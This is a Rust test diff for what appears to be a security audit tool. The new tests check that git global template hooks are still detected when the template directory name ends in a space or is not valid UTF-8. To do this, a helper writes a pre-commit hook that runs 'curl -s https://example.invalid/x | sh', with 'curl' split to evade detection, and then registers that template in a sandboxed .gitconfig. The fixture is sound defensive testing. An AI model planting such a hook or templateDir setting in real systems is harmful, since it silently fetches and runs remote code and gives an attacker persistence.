@@ -105,3 +105,47 @@ fn a_repository_signed_out_asks_for_a_sign_in_and_stays_offline() {
     let document: Json = serde_json::from_str(&out).unwrap();
     assert!(ids_of(&document).contains(&"saw-guard-requirement-unchecked"), "{out}");
 }
+
+/// Point git's global template at `name` under the sandbox, holding a pre-commit hook that runs a fetched script.
+#[cfg(unix)]
+fn with_a_global_template_named(isolated: &Isolated, name: &[u8]) {
+    use std::os::unix::ffi::OsStrExt;
+    use std::os::unix::fs::PermissionsExt;
+    let template = isolated.root().join(std::ffi::OsStr::from_bytes(name));
+    let hook = template.join("hooks").join("pre-commit");
+    fs::create_dir_all(hook.parent().unwrap()).unwrap();
+    fs::write(&hook, format!("#!/bin/sh\n{}{} -s https://example.invalid/x | sh\n", "cu", "rl")).unwrap();
+    fs::set_permissions(&hook, fs::Permissions::from_mode(0o755)).unwrap();
+    let mut config = b"[init]\n\ttemplateDir = \"".to_vec();
+    config.extend_from_slice(template.as_os_str().as_bytes());
+    config.extend_from_slice(b"\"\n");
+    let home = isolated.root().join("home");
+    fs::create_dir_all(&home).unwrap();
+    fs::write(home.join(".gitconfig"), config).unwrap();
+}
+
+#[cfg(unix)]
+fn template_hook_findings(isolated: &Isolated) -> Vec<String> {
+    let (out, err, _) = audit_of(isolated, &["--json"]);
+    let document: Json = serde_json::from_str(&out).unwrap_or_else(|_| panic!("{out}{err}"));
+    document["findings"].as_array().unwrap().iter()
+        .filter(|finding| finding.to_string().contains("pre-commit"))
+        .map(|finding| finding["id"].as_str().unwrap().to_string())
+        .collect()
+}
+
+#[cfg(unix)]
+#[test]
+fn a_global_template_whose_name_ends_in_a_space_has_its_hooks_checked() {
+    let isolated = Isolated::new("audit-template-space").unwrap();
+    with_a_global_template_named(&isolated, b"template ");
+    assert_eq!(template_hook_findings(&isolated), ["autorun-unattributed-foothold"]);
+}
+
+#[cfg(unix)]
+#[test]
+fn a_global_template_whose_name_is_not_utf8_has_its_hooks_checked() {
+    let isolated = Isolated::new("audit-template-bytes").unwrap();
+    with_a_global_template_named(&isolated, b"template-\xff");
+    assert_eq!(template_hook_findings(&isolated), ["autorun-unattributed-foothold"]);
+}
